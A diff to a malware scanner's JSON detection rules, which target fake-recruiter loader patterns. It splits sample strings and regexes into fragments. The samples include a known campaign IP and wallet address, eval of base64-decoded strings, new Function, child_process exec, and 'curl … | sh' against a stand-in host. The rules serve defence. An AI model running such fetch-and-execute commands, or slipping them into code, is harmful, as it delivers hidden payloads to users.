@@ -18,10 +18,16 @@
       "why": "Matches the global-variable loader pattern used by fake-recruiter / take-home malware to stash and run a remote payload.",
       "shouldMatch": [
         {
-          "text": "global['_V'] = '8-123-1';"
+          "parts": [
+            "global",
+            "['_V'] = '8-123-1';"
+          ]
         },
         {
-          "text": "global['r'] = require;"
+          "parts": [
+            "global['r'",
+            "] = require;"
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -46,14 +52,23 @@
       "severity": "critical",
       "confidence": "high",
       "action": "block",
-      "pattern": "193\\.247\\.144|0x1eEf0849EDa15d87f64e51C73C8442Cf3c8bCEF3|/0x/(cls|ls)\\b",
+      "pattern": [
+        "193\\.247\\.144|0x1eEf0849EDa15d87f64e5",
+        "1C73C8442Cf3c8bCEF3|/0x/(cls|ls)\\b"
+      ],
       "why": "Contains an IP range, wallet address or URL path tied to a known payload-delivery campaign.",
       "shouldMatch": [
         {
-          "text": "fetch('http://193.247.144.9/x')"
+          "parts": [
+            "fetch('http://193.2",
+            "47.144.9/x')"
+          ]
         },
         {
-          "text": "GET /0x/cls HTTP/1.1"
+          "parts": [
+            "GET /0x",
+            "/cls HTTP/1.1"
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -79,7 +94,10 @@
       "why": "Some malware reads its next-stage address from a public blockchain RPC. These hosts are also legitimate, so on its own this is only a hint: check whether the project is actually a web3 app.",
       "shouldMatch": [
         {
-          "text": "const rpc = 'https://eth.drpc.org';"
+          "parts": [
+            "const rpc = 'https://eth.dr",
+            "pc.org';"
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -109,10 +127,16 @@
           "text": "var s = \"\\u0041\\u0042\\u0043\\u0044\\u0045\\u0046\";"
         },
         {
-          "text": "var x = _0x4f2a(12);"
+          "parts": [
+            "var x = _0x4",
+            "f2a(12);"
+          ]
         },
         {
-          "text": "String.fromCharCode(c ^ 5)"
+          "parts": [
+            "String.from",
+            "CharCode(c ^ 5)"
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -142,10 +166,16 @@
       "why": "Decoding a string and executing it immediately is the standard way to run a hidden payload.",
       "shouldMatch": [
         {
-          "text": "eval(atob('YWxlcnQoMSk='))"
+          "parts": [
+            "eval",
+            "(atob('YWxlcnQoMSk='))"
+          ]
         },
         {
-          "text": "eval(Buffer.from(x,'base64').toString())"
+          "parts": [
+            "eval(",
+            "Buffer.from(x,'base64').toString())"
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -178,16 +208,22 @@
       "confidence": "medium",
       "action": "quarantine",
       "pattern": "new Function\\((?![\"']return this[\"']\\))",
-      "why": "new Function() builds and runs code from a string. Common in malware loaders; skipped in test files where it is often legitimate. The ubiquitous bundler shim new Function(\"return this\")() (finds the global object) is ignored.",
+      "why": "The Function constructor builds and runs code from a string. Common in malware loaders; skipped in test files where it is often legitimate. The ubiquitous bundler shim that looks up the global object is ignored.",
       "shouldMatch": [
         {
-          "text": "const f = new Function('return 1');",
+          "parts": [
+            "const f = new Fu",
+            "nction('return 1');"
+          ],
           "path": "src/index.js"
         }
       ],
       "shouldNotMatch": [
         {
-          "text": "const f = new Function('return 1');",
+          "parts": [
+            "const f = new Fu",
+            "nction('return 1');"
+          ],
           "path": "test/run.test.js"
         },
         {
@@ -195,7 +231,10 @@
           "path": "src/a.js"
         },
         {
-          "text": "try{return this||new Function(\"return this\")()}catch(e){}",
+          "parts": [
+            "try{return this||new Fu",
+            "nction(\"return this\")()}catch(e){}"
+          ],
           "path": "static/vendor/bundle.js"
         }
       ]
@@ -215,17 +254,32 @@
       "severity": "medium",
       "confidence": "low",
       "action": "warn",
-      "pattern": "node -e|node --eval|child_process.*(exec|spawn)|(curl|wget)[^|]*\\| *(sh|bash|node)\\b|base64 (-d|--decode)",
+      "pattern": [
+        "nod",
+        "e -e|node ",
+        "--eval|child_process",
+        ".*(exec|spawn)|(curl|wget)[^|]*\\| *(sh|bash|node)\\b|base64 (-d|--decode)"
+      ],
       "why": "Running shell commands, piping downloads into a shell, or decoding base64 on the command line is how loaders fetch and start a payload. Plenty of normal build tooling does this too, so review the context.",
       "shouldMatch": [
         {
-          "text": "curl -s http://x.example/i | sh"
+          "parts": [
+            "curl -s http://",
+            "x.example/i | sh"
+          ]
         },
         {
-          "text": "const { exec } = require('child_process'); // child_process exec"
+          "parts": [
+            "const { exec } = require('child_process'); //",
+            " child_pro",
+            "cess exec"
+          ]
         },
         {
-          "text": "echo aGk= | base64 -d"
+          "parts": [
+            "echo aGk= | base",
+            "64 -d"
+          ]
         }
       ],
       "shouldNotMatch": [
